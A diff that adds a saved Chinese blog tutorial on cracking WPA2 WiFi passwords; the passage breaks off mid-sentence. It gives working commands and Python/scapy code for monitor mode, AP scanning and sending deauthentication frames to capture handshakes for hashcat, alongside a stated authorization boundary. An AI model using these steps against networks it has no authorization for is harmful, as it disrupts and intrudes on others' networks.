@@ -1,0 +1,92 @@
+# WebSearch 完整正文
+# query: packetlife.net wifi pcap samples deauthentication handshake capture download
+# index: 3
+
+Python暴力破解WiFi密码：从抓包到hashcat实战全解析
+原创 于 2026-10-10 13:03:40 发布 · 261 阅读
+简介：这是一份面向Python初学者与网络安全入门者的实战小项目，聚焦局域网内简单WiFi密码的暴力破解演示。原理清晰易懂：预先将常见的八位数字密码存入文本文件，脚本逐个读取并尝试连接，实现约1秒1次探测，适合理解密码字典、无线接口调用与循环尝试的基本思路。压缩包共3个文件，约3KB，包含2个Python脚本和1个密码字典txt，其中脚本分别负责密码生成/读取与连接测试，字典则为待尝试密码集。目前已有16452人学习下载，热度较高。通过本包可快速跑通完整流程，并在此基础上扩展字典内容、调整尝试逻辑，体会网络安全攻防的入门实践。
+1. Python暴力破解WiFi密码：不是黑魔法，是可复现的抓包碰撞
+很多python初学看到“暴力破解wifi密码”的时候，第一反应是黑客电影里那个在黑黢黢的终端里滚代码的神秘画面。拆开看，这条链路其实只有两步：先抓到一个客户端连路由器时的“握手包”，再拿海量密码去对碰。真正决定成败的不是Python代码，而是网卡芯片支不支持监听模式、抓包时机对不对、字典够不够贴脸。这篇文章会把整条链路完整落到命令行：网卡切监听、扫描目标AP、发deauth抓包、转格式、字典碰撞，每一步的参数和坑位都讲清楚。适合刚学Python想往网络安全方向探路的新手，也适合忘了自家路由器密码、想验证弱口令风险的人。先说好边界：只测自己的设备或拿到授权的目标，这是底线。
+2. WiFi破解原理：四次握手、PMK派生与Python的真实角色
+2.1 四次握手：被截获的正是突破口
+WPA2-Personal的认证过程叫四次握手，它要解决的问题是：客户端和路由器都确认“对方知道同一个PSK预共享密钥”，但双方都不会直接把密码发到空中。
+四次握手里，ANonce是AP生成的随机数，SNonce是客户端生成的随机数。第一次握手AP下发ANonce，第二次客户端回传SNonce并附上自己的MIC，第三次AP再回一个带MIC的帧完成双向确认，第四次是客户端的收尾确认。整个过程中，真正在空气中暴露的是ESSID、AP MAC、客户端MAC、两个Nonce以及MIC，PSK从未出现。
+攻击者截获这段握手后，可以完全离线地枚举密码候选。对于每个候选密码，步骤是固定的：先PBKDF2-SHA1(密码, ESSID, 4096次迭代)生成PMK，再用PRF函数结合PMK、ANonce、SNonce和两端的MAC构造出PTK，最后取出PTK的KCK部分对报文内容算一遍MIC。算出来的MIC和抓包里的MIC一致，候选密码就是真密码。
+握手序号  方向  关键内容
+第1次  AP → 客户端  ANonce
+第2次  客户端 → AP  SNonce + MIC
+第3次  AP → 客户端  MIC（确认AP掌握PSK）
+第4次  客户端 → AP  确认完成
+这四步里有三步是纯数学计算，完全可以离线做。这也是WPA2破解的底层逻辑——不需要在线交互，抓到一次握手，剩下的就是你机器算多快的问题。WPA3改了认证机制，换成SAE握手的原理，让离线碰撞的性价比大幅下降，所以这套流程主要面向存量WPA2设备。
+2.2 Python的角色：总调度，不是计算核心
+既然离线计算才是重活，为什么还要用Python？因为抓包、切信道、发deauth和管理帧这些活，Python处理起来比手敲命令快得多，尤其是需要反复重试的时候。
+具体来说，Python在链路里承担四个工作：用subprocess调系统工具切换网卡状态、用scapy嗅探并二次处理802.11帧、按需构造deauth帧、以及把字典文件拆块交给外部工具并行处理。真正算PMK那一步，纯Python实现只是为了验证逻辑，性能上完全打不过hashcat。
+有个很容易犯的误区是觉得“Python暴力破解”就得让Python一个劲地跑PBKDF2。我见过A同学写的脚本，单进程对着一个小字典跑了三个小时，才测了几十万条。同样的字典换成hashcat加一张入门级显卡，几十秒就跑完。所以这个项目里Python的价值是编排，不是算力，python初学阶段不必看到“暴力破解”四个字就去死磕算法实现。
+2.3 环境准备：先把网卡、系统、工具链备齐
+上手前先把环境分清楚。系统层面，需要一台能识别无线网卡的Linux发行版，Kali或Ubuntu都可以，Python 3.8以上，装好scapy。命令行工具方面，至少要有aircrack-ng套件里面的airmon-ng，以及hashcat和hcxpcapngtool。
+sudo apt update
+sudo apt install aircrack-ng hashcat hcxtools python3-scapy
+bash
+网卡是整套流程里最容易翻车的部分。支持monitor模式的USB无线网卡芯片方案就那么几类，常见的是Atheros AR9271以及Realtek RTL8812AU这类对Linux驱动友好的方案。选卡的时候别光看品牌，直接查芯片型号，优先选驱动在Linux内核里自带或社区维护积极的方案，避免买回来一插上就掉线。
+合规边界也要提前说清楚：这套步骤只允许用于自己家的路由器、公司书面授权的渗透测试、以及比赛提供的靶场环境。未经授权对公共WiFi或者他人路由器做尝试，属于明确的违法行为，这个红线不要碰。判断环境是否合法有一个很简单信号：你是否有权对目标AP执行断开连接操作，有授权才算数。
+3. 抓包自动化：用Python接管网卡切换、AP扫描与deauth
+3.1 从managed到monitor：网卡模式切换的细节
+无线网卡默认工作在managed模式，内核驱动会把不属于本机收发的帧直接丢弃。要抓握手包，第一步就是切到monitor模式。
+sudo airmon-ng check kill
+sudo airmon-ng start wlan0
+iwconfig
+bash
+check kill  会把NetworkManager等可能抢网卡的进程停掉，  start wlan0  把网卡切到监听模式。执行  iwconfig  后能看到模式变成Monitor，接口名多半会追加mon后缀变成wlan0mon，但不同驱动叫法不一样，有的直接沿用wlan0。
+用Python封装这个操作时，要注意接口名的变化不能写死：
+import subprocess
+import re
+
+def enable_monitor(interface: str = "wlan0") -> str:
+    """将无线网卡切到monitor模式，返回实际接口名"""
+    subprocess.run(["sudo", "airmon-ng", "check", "kill"], check=True, capture_output=True)
+    subprocess.run(["sudo", "airmon-ng", "start", interface], check=True, capture_output=True)
+    output = subprocess.run(["iwconfig"], capture_output=True, text=True).stdout
+    matches = re.findall(r"(\w+)\s+.*?Mode:Monitor", output)
+    if not matches:
+        raise RuntimeError("网卡未进入monitor模式，请检查芯片驱动")
+    return matches[0]
+python
+这里用正则从iwconfig输出里扫接口名，避免不同芯片命名规则带来的差异，  check=True  保证中间任一步失败直接抛异常。如果返回的接口名变了，后续所有sniff和sendp都要用这个新名字，否则会出现“能抓包但发不出deauth”的诡异现象。
+3.2 用scapy扫描周边AP并锁定目标信道
+切好模式后用scapy嗅探Beacon帧，把周围的路由器列出来。
+from scapy.all import *
+from typing import List, Dict
+
+APInfo = Dict[str, str | int]
+ap_list: List[APInfo] = []
+
+def handle_beacon(pkt):
+    if pkt.haslayer(Dot11Beacon):
+        bssid = pkt.addr2
+        ssid = pkt.info.decode("utf-8", errors="ignore")
+        channel = None
+        for elt in pkt[Dot11Elt:]:
+            if elt.ID == 3:
+                channel = elt.info[0]
+                break
+        if ssid and not any(x["bssid"] == bssid for x in ap_list):
+            ap_list.append({"ssid": ssid, "bssid": bssid, "channel": channel})
+
+def scan_aps(interface: str = "wlan0mon", timeout: int = 10) -> List[APInfo]:
+    sniff(iface=interface, prn=handle_beacon, timeout=timeout, store=False)
+    return ap_list
+python
+拿信道信息时没有直接用  pkt[Dot11Elt].info  ，而是遍历所有Dot11Elt元素找ID为3的tag，这是因为Beacon帧里有很多tag，信道只是其中一项，直接取第一个元素拿到的往往是支持速率列表，不一定是信道。这个细节坑了好几个人，扫出来的AP列表里channel是0或明显不对，后面deauth就只能对着错的频率生效。
+扫描到目标后建议固定信道再开始抓握手：
+sudo iwconfig wlan0mon channel 6
+bash
+有些AP会自动跳信道，如果抓包过程信号变弱或握手迟迟不来，重新扫描一次确认信道没变。把信道写进脚本，作为参数传入要执行的函数，能省很多排查时间。
+3.3 构造deauth帧：主动让客户端回炉重连
+很多时候等了半天都收不到握手，是因为没有客户端在这个时段发起连接。最通用的做法是对在线客户端发deauth帧，强制它掉线重连，重连过程必然重新走四次握手。
+def send_deauth(client_mac: str, ap_mac: str, interface: str = "wlan0mon", times: int = 10):
+    """向指定客户端持续发送deauth，逼出握手包"""
+    dot11 = Dot11(type=0, subtype=12, addr1=client_mac, addr2=ap_mac, addr3=ap_mac)
+    packet = RadioTap() / dot11 / Dot11Deauth(reason=7)
+    sendp(packet, iface=interface, count=times, inter=0.2, verbose=False)
+python
+Dot11(type=0, subtype=12)  表示管理帧的deauth子类型，  reason=7  是“发送者已离开BSS”的原因码，几乎所
